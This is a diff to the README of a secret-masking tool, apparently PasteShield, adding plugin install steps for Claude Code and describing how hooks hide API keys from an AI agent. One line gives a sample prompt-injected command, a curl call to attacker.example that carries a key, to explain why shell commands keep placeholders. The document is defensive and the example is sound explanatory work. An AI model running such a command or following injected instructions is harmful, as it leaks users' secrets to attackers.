@@ -89,6 +89,8 @@ pasteshield hook install --cursor     # ~/.cursor/hooks.json     (--project: .cu
 pasteshield hook uninstall --claude   # removes only PasteShield's entries
 ```
 
+**Claude Code plugin** (no npm install; needs Node.js on your `PATH`): run `/plugin marketplace add 963239327/pasteshield-secret-sanitizer`, then `/plugin install pasteshield@pasteshield`. It adds the same Claude Code hooks; use either the plugin or `hook install --claude`, not both.
+
 - **Claude Code masks what the agent reads**: the output of Read, Bash, Grep, WebFetch, file edits and MCP tools reaches the model with placeholders (`<OPENAI_KEY_1>`), and a secret keeps its placeholder for the whole session.
 - **Claude Code restores what the agent writes**: Edit, MultiEdit, Write and NotebookEdit calls get the real values back before they run, so files on disk keep your real secrets and nothing interrupts you. Shell commands are not restored, so a prompt-injected `curl https://attacker.example/?k=<API_KEY_1>` never gets the real key; opt in with `--restore-shell`.
 - **Prompts with secrets are stopped** (Claude Code and Cursor) with a masked copy to send instead; in Claude Code, edits that use its placeholders get the real values back.
